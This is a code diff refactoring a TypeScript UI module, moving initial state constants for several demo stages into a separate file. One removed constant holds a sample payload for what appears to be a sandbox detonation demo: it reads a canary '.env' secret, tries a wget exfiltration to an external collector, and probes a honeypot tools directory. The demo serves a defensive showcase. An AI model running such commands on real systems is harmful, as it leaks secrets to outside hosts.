@@ -1,3 +1,5 @@
+import { INITIAL_FAULT_STATE, INITIAL_VALKEY_STATE, INITIAL_HEISEN_STATE, INITIAL_SPLIT_STATE, INITIAL_DETONATE_STATE } from "./stages-initial";
+export { INITIAL_FAULT_STATE, INITIAL_VALKEY_STATE, INITIAL_HEISEN_STATE, INITIAL_SPLIT_STATE, INITIAL_DETONATE_STATE };
 import type { Html } from "effect/ui/html";
 
 export interface FaultCut {
@@ -23,16 +25,7 @@ export interface FaultDiskState {
   readonly cuts: ReadonlyArray<FaultCut>;
 }
 
-export const INITIAL_FAULT_STATE: FaultDiskState = {
-  mode: "unsafe",
-  loading: false,
-  error: null,
-  wallMs: null,
-  journalOps: 0,
-  pragma: "",
-  summary: null,
-  cuts: [],
-};
+
 
 export interface ValkeyKeyRow {
   readonly key: string;
@@ -57,14 +50,7 @@ export interface ValkeyStageState {
   readonly keys: ReadonlyArray<ValkeyKeyRow>;
 }
 
-export const INITIAL_VALKEY_STATE: ValkeyStageState = {
-  jumpSeconds: 360,
-  loading: false,
-  error: null,
-  wallMs: null,
-  snapshot: null,
-  keys: [],
-};
+
 
 export interface HeisenRun {
   readonly seed: number;
@@ -88,27 +74,7 @@ export interface HeisenbugState {
   readonly runs: ReadonlyArray<HeisenRun>;
 }
 
-export const INITIAL_HEISEN_STATE: HeisenbugState = {
-  script: [
-    'seed=$(cat /workspace/.spore_seed)',
-    'echo "running worker with seed=$seed"',
-    'rem=$((seed % 7))',
-    'if [ "$rem" -eq 3 ]; then',
-    '  echo "RACE_DETECTED: lock order inversion on seed=$seed (bucket=$rem)" >&2',
-    '  exit 42',
-    'fi',
-    'echo "OK: ledger checksum balanced (bucket=$rem)"',
-  ].join("\n"),
-  loading: false,
-  error: null,
-  wallMs: null,
-  replay: false,
-  failingSeed: null,
-  passedCount: 0,
-  failedCount: 0,
-  divergence: null,
-  runs: [],
-};
+
 
 export interface SplitNode {
   readonly id: string;
@@ -132,14 +98,7 @@ export interface SplitBrainState {
   readonly nodes: ReadonlyArray<SplitNode>;
 }
 
-export const INITIAL_SPLIT_STATE: SplitBrainState = {
-  loading: false,
-  error: null,
-  wallMs: null,
-  splitDetected: false,
-  conflictSummary: "",
-  nodes: [],
-};
+
 
 export interface DetonateState {
   readonly payload: string;
@@ -160,31 +119,7 @@ export interface DetonateState {
   readonly blockedReasons: ReadonlyArray<string>;
 }
 
-export const INITIAL_DETONATE_STATE: DetonateState = {
-  payload: [
-    'echo "1) Reading planted canary secret..."',
-    'cat /workspace/.env',
-    'echo "2) Attempting exfiltration to external collector..."',
-    'wget -qO- -T 2 http:' + '//1.1.1.1/collect 2>&1 || true',
-    'echo "3) Checking /mnt/mcp honeypot..."',
-    'ls /mnt/mcp/peer/tools | head -n 3',
-  ].join("\n"),
-  loading: false,
-  error: null,
-  wallMs: null,
-  box: null,
-  verdict: null,
-  blocked: false,
-  canaryTouched: false,
-  networkAttempts: 0,
-  receiptHash: null,
-  pdfReady: false,
-  pdfUrl: null,
-  typstError: null,
-  rego: "",
-  stdout: "",
-  blockedReasons: [],
-};
+
 
 export interface UnhingedActions<M> {
   readonly onFaultMode: (mode: "unsafe" | "delete" | "wal") => M;
